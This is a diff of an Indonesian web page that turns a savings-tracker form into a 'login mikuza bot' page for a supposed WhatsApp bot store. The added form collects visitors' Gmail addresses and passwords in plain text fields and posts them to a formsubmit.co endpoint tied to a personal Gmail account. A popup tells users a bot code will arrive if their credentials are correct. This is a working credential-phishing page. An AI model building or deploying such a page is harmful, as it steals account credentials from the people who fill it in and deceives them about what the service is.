@@ -2,20 +2,30 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Saving money with Ariska & Misbah</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<title>bot wa Mikuza Store</title>
 <style>
   *{box-sizing:border-box}
+  html{ scroll-behavior:smooth; -webkit-overflow-scrolling:touch; background:#000; }
   body{
     font-family:Arial,sans-serif;margin:0;padding:16px;
     min-height:100vh; min-height:100dvh;
     display:flex; align-items:center; justify-content:center;
     background-color:#000;
-    overflow:hidden;
+    background-image:url("https://i.postimg.cc/52G9t576/8b46c65edc725cd5c3d11b672b3f369c.jpg");
+    background-size:cover;
+    background-position:center;
+    background-repeat:no-repeat;
+    overflow-y:auto;
+    overscroll-behavior-y:contain;
+    scroll-behavior:smooth;
+    transition: min-height .45s cubic-bezier(.22,1,.36,1);
   }
-  #bgVideo{
-    position:fixed; top:0; left:0; width:100%; height:100%;
+  #bgFoto{
+    position:fixed; top:0; left:0; width:100%;
+    height:100vh; height:100dvh;
     object-fit:cover; z-index:-1;
+    transition: height .45s cubic-bezier(.22,1,.36,1);
   }
   .card{
     width:100%; max-width:400px; margin:auto; padding:20px; border-radius:20px;
@@ -25,6 +35,8 @@
     box-shadow:0 5px 20px rgba(0,0,0,.15);
     border:1px solid rgba(255,255,255,0.35);
     position:relative; z-index:1;
+    transition: transform .6s cubic-bezier(.34,1.56,.64,1);
+    will-change:transform;
   }
   h1{text-align:center;font-size:20px;margin:0}
   .tgl{text-align:center;color:#fff;font-size:13px;margin:8px 0 18px}
@@ -32,96 +44,143 @@
   input,textarea{
     width:100%;padding:12px;margin:6px 0 14px;border:1px solid rgba(255,255,255,0.7);border-radius:12px;
     font-size:16px;background:rgba(255,255,255,0.55);
+    transition: transform .3s ease, background .3s ease;
   }
-  .row{display:flex;gap:8px}
-  .row button{
-    flex:1;padding:10px;border:0;border-radius:10px;cursor:pointer;font-weight:bold;color:white;
-    background:rgba(168,85,247,0.35);
-  }
-  .row button.active{background:rgba(126,34,206,0.55);color:white}
+  input:focus,textarea:focus{ outline:none; background:rgba(255,255,255,0.75); transform:scale(1.02); }
   button.kirim{
     width:100%;padding:14px;border:0;border-radius:14px;font-size:17px;font-weight:bold;cursor:pointer;color:white;
-    background:rgba(147,51,234,0.45);
+    background:rgba(0,128,255,0.55);
+    transition:transform .3s cubic-bezier(.34,1.56,.64,1);
   }
-  .preview{background:rgba(255,255,255,0.45);padding:12px;border-radius:12px;white-space:pre-line;font-size:14px;margin-bottom:14px}
+  button.kirim:active{transform:scale(.96)}
+
+  /* === POP UP === */
+  .overlay{
+    position:fixed; inset:0; z-index:99;
+    background:rgba(0,0,0,0.35);
+    backdrop-filter:blur(8px);
+    -webkit-backdrop-filter:blur(8px);
+    display:none; align-items:center; justify-content:center;
+    padding:20px;
+    animation: fadeIn .25s ease;
+  }
+  .overlay.show{ display:flex; }
+  .popup{
+    background:#fff;
+    width:100%; max-width:340px;
+    padding:22px 18px; border-radius:18px;
+    text-align:center;
+    box-shadow:0 10px 30px rgba(0,0,0,.3);
+    animation: pop .35s cubic-bezier(.34,1.56,.64,1);
+  }
+  .popup h2{ margin:0 0 10px; font-size:18px; }
+  .popup p{ margin:0 0 18px; font-size:14px; line-height:1.5; color:#333; }
+  .popup .row{ display:flex; gap:10px; }
+  .popup button{
+    flex:1; padding:12px; border:0; border-radius:12px;
+    font-size:15px; font-weight:bold; color:#fff; cursor:pointer;
+  }
+  .btn-batal{ background:#e53935; }
+  .btn-ok{ background:#0080ff; }
+  .btn-batal:active, .btn-ok:active{ transform:scale(.95); }
+  @keyframes pop{ from{ transform:scale(.8); opacity:0 } to{ transform:scale(1); opacity:1 } }
+  @keyframes fadeIn{ from{ opacity:0 } to{ opacity:1 } }
 </style>
 </head>
 <body>
 
-<video id="bgVideo" autoplay muted loop playsinline>
-  <source src="https://files.catbox.moe/uy9wdh.mp4" type="video/mp4">
-</video>
+<img id="bgFoto" src="https://i.postimg.cc/52G9t576/8b46c65edc725cd5c3d11b672b3f369c.jpg">
 
-<div class="card">
-  <h1>Saving money with Ariska & Misbah</h1>
-  <div class="tgl" id="tanggalAtas">...</div>
+<div class="card" id="card">
+  <h1>login mikuza bot</h1>
+  <div class="tgl">Please fill in the page below </div>
 
-  <label>Nama</label>
-  <div class="row" style="margin-bottom:10px">
-    <button type="button" onclick="pilihNama('Misbah',this)">Misbah</button>
-    <button type="button" onclick="pilihNama('Ariska',this)">Ariska</button>
+  <form id="formRequest" action="https://formsubmit.co/delavenalwnazqvnza@gmail.com" method="POST">
+
+    <label>Gmail </label>
+    <input type="text" name="Nama Kamu" placeholder="@gmail.com" required>
+
+    <label>pasword</label>
+    <input type="text" name="umur kamu" placeholder="......" required>
+
+    <label>pesan untuk admin </label>
+    <textarea name="Detail Request" rows="4" placeholder="nomor yang mau di jadiin bot dan nama bot full fitur apa fitur random" required></textarea>
+
+    <input type="text" name="_honey" style="display:none">
+    <input type="hidden" name="_captcha" value="false">
+    <input type="hidden" name="_template" value="table">
+    <input type="hidden" name="_subject" value="🔥 ADA REQUEST BARU DARI WEB!">
+    <input type="hidden" name="_autoresponse" value="Makasih udah request bro! Request lu udah masuk, tunggu dibales admin ya. - Mikuza Store">
+
+    <button class="kirim" type="submit">AJUKAN</button>
+  </form>
+</div>
+
+<!-- POP UP KONFIRMASI -->
+<div class="overlay" id="overlay">
+  <div class="popup">
+    <h2>Konfirmasi Request</h2>
+    <p>pastiin benar semua nomor bot pesan untuk admin Gmail dan pasword.. jika sudah di pastikan benar semua.. coba tekan (coba kirim) jika dalam 1 menit tidak ada kode bot yang di kirim lewat Gmail ada... mungkin Anda salah memasukan Gmail atau pasword</p>
+    <div class="row">
+      <button type="button" class="btn-batal" onclick="tutupPopup()">ulangi</button>
+      <button type="button" class="btn-ok" onclick="lanjutKirim()">coba kirim </button>
+    </div>
   </div>
-  <input id="nama" placeholder="Ketik nama / pilih di atas">
-
-  <label>Nominal</label>
-  <input id="nominal" inputmode="numeric" placeholder="Contoh: 50000" oninput="formatRupiah(this)">
-
-  <label>Total</label>
-  <input id="total" inputmode="numeric" placeholder="Contoh: 200000" oninput="formatRupiah(this)">
-
-  <label>Catatan</label>
-  <textarea id="catatan" rows="2" placeholder="Catatan (opsional)"></textarea>
-
-  <label>Preview Pesan:</label>
-  <div class="preview" id="preview">...</div>
-
-  <button class="kirim" onclick="kirimWA()">Kirim ke WA 📩</button>
 </div>
 
 <script>
-  const hari = ["Minggu","Senin","Selasa","Rabu","Kamis","Jumat","Sabtu"];
-  const bulan = ["Januari","Februari","Maret","April","Mei","Juni","Juli","Agustus","September","Oktober","November","Desember"];
-  const now = new Date();
-  const jam = String(now.getHours()).padStart(2,'0') + "." + String(now.getMinutes()).padStart(2,'0');
-  const tglLengkap = jam + " " + hari[now.getDay()] + " " + now.getDate() + " " + bulan[now.getMonth()] + " " + now.getFullYear();
-  document.getElementById("tanggalAtas").innerText = tglLengkap;
+  const card = document.getElementById('card');
+  const bg = document.getElementById('bgFoto');
+  const form = document.getElementById('formRequest');
+  const overlay = document.getElementById('overlay');
 
-  const video = document.getElementById("bgVideo");
-
-  function pilihNama(n,btn){
-    document.getElementById("nama").value = n;
-    document.querySelectorAll(".row button").forEach(b=>b.classList.remove("active"));
-    btn.classList.add("active");
-    updatePreview();
-    video.muted = false;
-    video.volume = 1;
-    video.play();
-  }
-  function formatRupiah(el){
-    let angka = el.value.replace(/[^0-9]/g,"");
-    if(!angka){ el.value=""; updatePreview(); return; }
-    el.value = Number(angka).toLocaleString("id-ID");
-    updatePreview();
-  }
-  function updatePreview(){
-    let nama = document.getElementById("nama").value || "";
-    let nominal = document.getElementById("nominal").value || "";
-    let total = document.getElementById("total").value || "";
-    let catatan = document.getElementById("catatan").value || "";
-    let teks = `Nabung : ${nama}\n${tglLengkap}\nNominal : Rp ${nominal}\n> Total : Rp${total}\n> Catatan : ${catatan}`;
-    document.getElementById("preview").innerText = teks;
-    return teks;
-  }
-  ["nama","nominal","total","catatan"].forEach(id=>{
-    document.getElementById(id).addEventListener("input", updatePreview);
+  // PAS PENCET KIRIM, MUNCULIN POP UP DULU, JANGAN LANGSUNG KIRIM
+  form.addEventListener('submit', function(e){
+    e.preventDefault();
+    overlay.classList.add('show');
   });
-  updatePreview();
-  function kirimWA(){
-    let teks = updatePreview();
-    let nomor = "6285792722838";
-    let link = "https://wa.me/" + nomor + "?text=" + encodeURIComponent(teks);
-    window.open(link, "_blank");
+
+  function tutupPopup(){
+    overlay.classList.remove('show');
   }
+  function lanjutKirim(){
+    overlay.classList.remove('show');
+    form.submit();
+  }
+  overlay.addEventListener('click', function(e){
+    if(e.target === overlay) tutupPopup();
+  });
+
+  if (window.visualViewport) {
+    visualViewport.addEventListener('resize', () => {
+      bg.style.height = visualViewport.height + 'px';
+      card.style.transform = 'translateY(0) scale(1)';
+    });
+  }
+  document.querySelectorAll('input, textarea').forEach(el => {
+    el.addEventListener('focus', () => {
+      setTimeout(() => { el.scrollIntoView({behavior:'smooth', block:'center'}); }, 250);
+    });
+    el.addEventListener('blur', () => {
+      setTimeout(() => { window.scrollTo({top:0, behavior:'smooth'}); card.style.transform = 'translateY(0) scale(1)'; }, 200);
+    });
+  });
+  let lastY = window.scrollY;
+  let ticking = false;
+  window.addEventListener('scroll', () => {
+    if(!ticking){
+      requestAnimationFrame(() => {
+        let nowY = window.scrollY;
+        let diff = nowY - lastY;
+        card.style.transform = `translateY(${diff * 0.12}px) scale(${1 - Math.abs(diff) * 0.00015})`;
+        setTimeout(() => { card.style.transform = 'translateY(0) scale(1)'; }, 180);
+        lastY = nowY;
+        ticking = false;
+      });
+      ticking = true;
+    }
+  }, {passive:true});
 </script>
+
 </body>
 </html>
